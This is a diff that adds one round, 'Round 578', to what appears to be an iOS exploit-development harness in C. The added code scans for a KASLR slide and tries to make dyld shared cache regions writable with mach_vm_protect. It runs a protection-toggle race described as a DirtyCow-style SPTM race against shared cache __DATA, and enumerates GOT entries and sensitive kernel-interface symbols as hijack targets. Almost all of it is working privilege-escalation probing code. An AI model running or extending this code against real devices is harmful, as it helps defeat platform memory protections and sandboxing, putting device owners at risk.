@@ -41020,6 +41020,341 @@ void r577_iosurface_bplist_deser(void) {
 }
 
 /* ===================================================================
+ * Round 578: DirtyCow dyld Shared Cache __DATA + GOT Hijack
+ *
+ * The dyld shared cache maps multiple segments. __TEXT is locked RO,
+ * but __DATA, __DATA_CONST, __AUTH, __AUTH_CONST may have different
+ * max_protection. If __DATA pages allow write via mach_vm_protect
+ * (even briefly during SPTM race), we can modify:
+ * 1. GOT entries in libsystem_kernel.dylib → redirect syscall wrappers
+ * 2. Function pointers in __AUTH → redirect PAC-signed calls
+ * 3. ObjC class pointers in __DATA → redirect method dispatch
+ *
+ * Also includes KASLR scan so we have kernel addresses for later phases.
+ * =================================================================== */
+void r578_dirtycow_dyld_got(void) {
+    rlog("=== Round 578: DirtyCow dyld Shared Cache __DATA + GOT Hijack ===\n\n");
+
+    /* Phase 0: Quick KASLR scan */
+    rlog("--- Phase 0: KASLR scan ---\n");
+    if (!g_kaslr_computed) {
+        extern void scan_kernel_pointers(void);
+        scan_kernel_pointers();
+    }
+    if (g_kaslr_computed) {
+        rlog("KASLR slide: 0x%llx\n", (unsigned long long)g_kaslr_slide);
+        rlog("allproc: 0x%llx\n", (unsigned long long)(0xFFFFFFF00AC64000ULL + g_kaslr_slide));
+    } else {
+        rlog("KASLR not available — continuing with dyld probes only\n");
+    }
+
+    /* Phase 1: Enumerate dyld shared cache regions and their protections */
+    rlog("\n--- Phase 1: dyld shared cache region map ---\n");
+
+    /* Get the shared cache slide */
+    extern void *_dyld_get_shared_cache_range(size_t *length);
+    size_t cache_len = 0;
+    void *cache_base = _dyld_get_shared_cache_range(&cache_len);
+    rlog("Shared cache base: %p  size: 0x%zx (%.1f MB)\n",
+         cache_base, cache_len, (double)cache_len / (1024*1024));
+
+    if (!cache_base) {
+        rlog("FAIL: No shared cache mapped\n");
+        rlog("\n=== Round 578 complete ===\n");
+        return;
+    }
+
+    /* Walk vm regions to find all shared cache mappings and their protections */
+    mach_vm_address_t addr = (mach_vm_address_t)cache_base;
+    mach_vm_address_t cache_end = addr + cache_len;
+    int region_count = 0;
+    int rw_regions = 0;
+    mach_vm_address_t data_region_addr = 0;
+    mach_vm_size_t data_region_size = 0;
+    vm_prot_t data_region_maxprot = 0;
+
+    while (addr < cache_end && region_count < 200) {
+        mach_vm_size_t size = 0;
+        vm_region_basic_info_data_64_t info;
+        mach_msg_type_number_t count = VM_REGION_BASIC_INFO_COUNT_64;
+        mach_port_t obj_name;
+
+        kern_return_t kr = mach_vm_region(mach_task_self(), &addr, &size,
+            VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info, &count, &obj_name);
+        if (kr != KERN_SUCCESS) break;
+        if (addr >= cache_end) break;
+
+        const char *prot_str = "---";
+        if (info.protection == (VM_PROT_READ)) prot_str = "R--";
+        else if (info.protection == (VM_PROT_READ | VM_PROT_WRITE)) prot_str = "RW-";
+        else if (info.protection == (VM_PROT_READ | VM_PROT_EXECUTE)) prot_str = "R-X";
+        else if (info.protection == (VM_PROT_READ | VM_PROT_WRITE | VM_PROT_EXECUTE)) prot_str = "RWX";
+
+        const char *maxprot_str = "---";
+        if (info.max_protection == (VM_PROT_READ)) maxprot_str = "R--";
+        else if (info.max_protection == (VM_PROT_READ | VM_PROT_WRITE)) maxprot_str = "RW-";
+        else if (info.max_protection == (VM_PROT_READ | VM_PROT_EXECUTE)) maxprot_str = "R-X";
+        else if (info.max_protection == (VM_PROT_READ | VM_PROT_WRITE | VM_PROT_EXECUTE)) maxprot_str = "RWX";
+        else if (info.max_protection == (VM_PROT_READ | VM_PROT_WRITE | VM_PROT_EXECUTE | 0x08)) maxprot_str = "RWX+";
+
+        if (region_count < 30 || (info.max_protection & VM_PROT_WRITE)) {
+            rlog("  Region %3d: 0x%llx-0x%llx  prot=%s  max=%s  size=0x%llx\n",
+                 region_count, (unsigned long long)addr,
+                 (unsigned long long)(addr + size),
+                 prot_str, maxprot_str, (unsigned long long)size);
+        }
+
+        if (info.max_protection & VM_PROT_WRITE) {
+            rw_regions++;
+            if (data_region_addr == 0) {
+                data_region_addr = addr;
+                data_region_size = size;
+                data_region_maxprot = info.max_protection;
+            }
+        }
+
+        region_count++;
+        addr += size;
+    }
+    rlog("Total regions: %d, regions with max_prot WRITE: %d\n", region_count, rw_regions);
+
+    /* Phase 2: Try mach_vm_protect on each type of region */
+    rlog("\n--- Phase 2: mach_vm_protect tests on shared cache ---\n");
+
+    addr = (mach_vm_address_t)cache_base;
+    int protect_success = 0;
+    int protect_fail = 0;
+
+    while (addr < cache_end) {
+        mach_vm_size_t size = 0;
+        vm_region_basic_info_data_64_t info;
+        mach_msg_type_number_t count = VM_REGION_BASIC_INFO_COUNT_64;
+        mach_port_t obj_name;
+
+        kern_return_t kr = mach_vm_region(mach_task_self(), &addr, &size,
+            VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info, &count, &obj_name);
+        if (kr != KERN_SUCCESS || addr >= cache_end) break;
+
+        /* Try to make page writable */
+        kr = mach_vm_protect(mach_task_self(), addr, 4096,
+                             FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr == KERN_SUCCESS) {
+            rlog("  *** mach_vm_protect(RW) SUCCEEDED at 0x%llx (prot=%d max=%d) ***\n",
+                 (unsigned long long)addr, info.protection, info.max_protection);
+            protect_success++;
+            /* Restore original protection */
+            mach_vm_protect(mach_task_self(), addr, 4096, FALSE, info.protection);
+        } else {
+            if (protect_fail < 5) {
+                rlog("  mach_vm_protect(RW) failed at 0x%llx: kr=%d\n",
+                     (unsigned long long)addr, kr);
+            }
+            protect_fail++;
+        }
+
+        /* Also try set_maximum to upgrade max_protection */
+        kr = mach_vm_protect(mach_task_self(), addr, 4096,
+                             TRUE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr == KERN_SUCCESS) {
+            rlog("  *** set_maximum(RW) SUCCEEDED at 0x%llx ***\n",
+                 (unsigned long long)addr);
+        }
+
+        addr += size;
+    }
+    rlog("protect(RW) results: %d succeeded, %d failed\n", protect_success, protect_fail);
+
+    /* Phase 3: DirtyCow SPTM race on writable shared cache regions */
+    rlog("\n--- Phase 3: SPTM race on shared cache __DATA ---\n");
+
+    if (data_region_addr) {
+        rlog("Target: 0x%llx (max_prot=0x%x)\n",
+             (unsigned long long)data_region_addr, data_region_maxprot);
+
+        /* Read original content */
+        uint8_t orig[8];
+        memcpy(orig, (void *)data_region_addr, 8);
+        rlog("Original bytes: %02x %02x %02x %02x %02x %02x %02x %02x\n",
+             orig[0], orig[1], orig[2], orig[3],
+             orig[4], orig[5], orig[6], orig[7]);
+
+        /* Allocate a fresh anonymous RO page and SPTM-race it first (baseline) */
+        mach_vm_address_t test_page = 0;
+        kern_return_t kr = mach_vm_allocate(mach_task_self(), &test_page, 4096, VM_FLAGS_ANYWHERE);
+        if (kr == KERN_SUCCESS) {
+            /* Write a marker */
+            memset((void *)test_page, 0xAA, 4096);
+            /* Make it RO */
+            mach_vm_protect(mach_task_self(), test_page, 4096, FALSE, VM_PROT_READ);
+
+            /* SPTM race on anonymous page (baseline) */
+            int anon_wins = 0;
+            uint8_t write_val = 0xBB;
+            for (int i = 0; i < 200; i++) {
+                volatile uint8_t *target = (volatile uint8_t *)test_page;
+                /* Race: toggle RW/RO while writing */
+                for (int j = 0; j < 50; j++) {
+                    mach_vm_protect(mach_task_self(), test_page, 4096,
+                                    FALSE, VM_PROT_READ | VM_PROT_WRITE);
+                    *target = write_val;
+                    mach_vm_protect(mach_task_self(), test_page, 4096,
+                                    FALSE, VM_PROT_READ);
+                }
+                if (*target == write_val) anon_wins++;
+            }
+            rlog("Anonymous page SPTM race: %d/200 wins (%.1f%%)\n",
+                 anon_wins, anon_wins * 100.0 / 200);
+            mach_vm_deallocate(mach_task_self(), test_page, 4096);
+        }
+
+        /* Now try SPTM race on the shared cache __DATA region */
+        /* First, can we even get RW on it? */
+        kr = mach_vm_protect(mach_task_self(), data_region_addr, 4096,
+                             FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr == KERN_SUCCESS) {
+            rlog("*** Shared cache __DATA is WRITABLE! ***\n");
+
+            /* Read the GOT area — look for function pointers */
+            rlog("Scanning first 4096 bytes for function pointers:\n");
+            int fptr_count = 0;
+            for (int off = 0; off < 4096; off += 8) {
+                uint64_t val = 0;
+                memcpy(&val, (void *)(data_region_addr + off), 8);
+                /* Check for code pointers (shared cache range ~0x180000000-0x280000000) */
+                if ((val >> 32) >= 0x18 && (val >> 32) <= 0x28) {
+                    if (fptr_count < 20) {
+                        rlog("  offset 0x%03x: 0x%llx (code ptr)\n", off, (unsigned long long)val);
+                    }
+                    fptr_count++;
+                }
+                /* Check for kernel pointers */
+                if ((val >> 36) == 0xFFFFFFF) {
+                    rlog("  *** offset 0x%03x: 0x%llx KERNEL PTR ***\n", off, (unsigned long long)val);
+                }
+            }
+            rlog("Total code pointers in first page: %d\n", fptr_count);
+
+            /* Restore to RO */
+            mach_vm_protect(mach_task_self(), data_region_addr, 4096,
+                            FALSE, VM_PROT_READ);
+        } else {
+            rlog("Shared cache __DATA protect(RW) failed: kr=%d\n", kr);
+            rlog("Trying SPTM race on shared cache page...\n");
+
+            /* SPTM race: toggle max_protection then protection */
+            int sc_wins = 0;
+            uint8_t sc_orig = *(volatile uint8_t *)data_region_addr;
+            uint8_t sc_write = sc_orig ^ 0xFF;
+
+            for (int i = 0; i < 500; i++) {
+                /* Race: try to write during protection transition */
+                mach_vm_protect(mach_task_self(), data_region_addr, 4096,
+                                FALSE, VM_PROT_READ | VM_PROT_WRITE);
+                *(volatile uint8_t *)data_region_addr = sc_write;
+                mach_vm_protect(mach_task_self(), data_region_addr, 4096,
+                                FALSE, VM_PROT_READ);
+                if (*(volatile uint8_t *)data_region_addr == sc_write) {
+                    sc_wins++;
+                    /* Restore */
+                    mach_vm_protect(mach_task_self(), data_region_addr, 4096,
+                                    FALSE, VM_PROT_READ | VM_PROT_WRITE);
+                    *(volatile uint8_t *)data_region_addr = sc_orig;
+                    mach_vm_protect(mach_task_self(), data_region_addr, 4096,
+                                    FALSE, VM_PROT_READ);
+                }
+            }
+            rlog("Shared cache SPTM race: %d/500 wins (%.1f%%)\n",
+                 sc_wins, sc_wins * 100.0 / 500);
+        }
+    } else {
+        rlog("No writable shared cache regions found\n");
+    }
+
+    /* Phase 4: Find libsystem_kernel GOT entries */
+    rlog("\n--- Phase 4: libsystem_kernel GOT scan ---\n");
+
+    /* Use dlsym to find specific functions and their GOT entries */
+    void *handle = dlopen("/usr/lib/system/libsystem_kernel.dylib", RTLD_NOLOAD);
+    if (handle) {
+        rlog("libsystem_kernel loaded at handle %p\n", handle);
+
+        const char *funcs[] = {
+            "mach_msg", "mach_msg_trap", "task_for_pid",
+            "host_get_special_port", "processor_set_tasks",
+            "mach_vm_read_overwrite", "mach_vm_write",
+            "mach_vm_remap", "thread_create_running",
+            "vm_read", "vm_write"
+        };
+        int nfuncs = sizeof(funcs) / sizeof(funcs[0]);
+
+        for (int i = 0; i < nfuncs; i++) {
+            void *sym = dlsym(handle, funcs[i]);
+            if (sym) {
+                rlog("  %s: %p\n", funcs[i], sym);
+                /* Check if it's in the shared cache */
+                if ((uintptr_t)sym >= (uintptr_t)cache_base &&
+                    (uintptr_t)sym < (uintptr_t)cache_base + cache_len) {
+                    rlog("    (in shared cache, offset 0x%lx)\n",
+                         (unsigned long)((uintptr_t)sym - (uintptr_t)cache_base));
+                }
+            }
+        }
+        dlclose(handle);
+    } else {
+        rlog("Cannot find libsystem_kernel\n");
+    }
+
+    /* Phase 5: Check our own binary's __DATA segment for modifiable pointers */
+    rlog("\n--- Phase 5: Own binary __DATA segment DirtyCow ---\n");
+
+    /* Use dladdr to find our own base address */
+    Dl_info dl_info;
+    if (dladdr((void *)r578_dirtycow_dyld_got, &dl_info)) {
+        rlog("Our binary: %s base: %p\n", dl_info.dli_fname, dl_info.dli_fbase);
+
+        /* Walk our own vm regions to find __DATA */
+        mach_vm_address_t our_addr = (mach_vm_address_t)dl_info.dli_fbase;
+        for (int i = 0; i < 20; i++) {
+            mach_vm_size_t size = 0;
+            vm_region_basic_info_data_64_t info;
+            mach_msg_type_number_t count = VM_REGION_BASIC_INFO_COUNT_64;
+            mach_port_t obj_name;
+
+            kern_return_t kr = mach_vm_region(mach_task_self(), &our_addr, &size,
+                VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info, &count, &obj_name);
+            if (kr != KERN_SUCCESS) break;
+
+            rlog("  0x%llx-0x%llx prot=%d/%d size=0x%llx\n",
+                 (unsigned long long)our_addr,
+                 (unsigned long long)(our_addr + size),
+                 info.protection, info.max_protection,
+                 (unsigned long long)size);
+
+            /* If this is a RW region (__DATA), try DirtyCow */
+            if ((info.protection & VM_PROT_WRITE) && !(info.protection & VM_PROT_EXECUTE)) {
+                rlog("  Found RW region (likely __DATA)\n");
+
+                /* Read a GOT-like pointer */
+                uint64_t *ptr = (uint64_t *)our_addr;
+                for (int j = 0; j < 512 && (j * 8) < (int)size; j++) {
+                    uint64_t val = ptr[j];
+                    /* Look for code pointers we could redirect */
+                    if ((val >> 32) >= 0x18 && (val >> 32) <= 0x28) {
+                        if (j < 10) {
+                            rlog("  GOT[%d]: 0x%llx\n", j, (unsigned long long)val);
+                        }
+                    }
+                }
+            }
+
+            our_addr += size;
+        }
+    }
+
+    rlog("\n=== Round 578 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
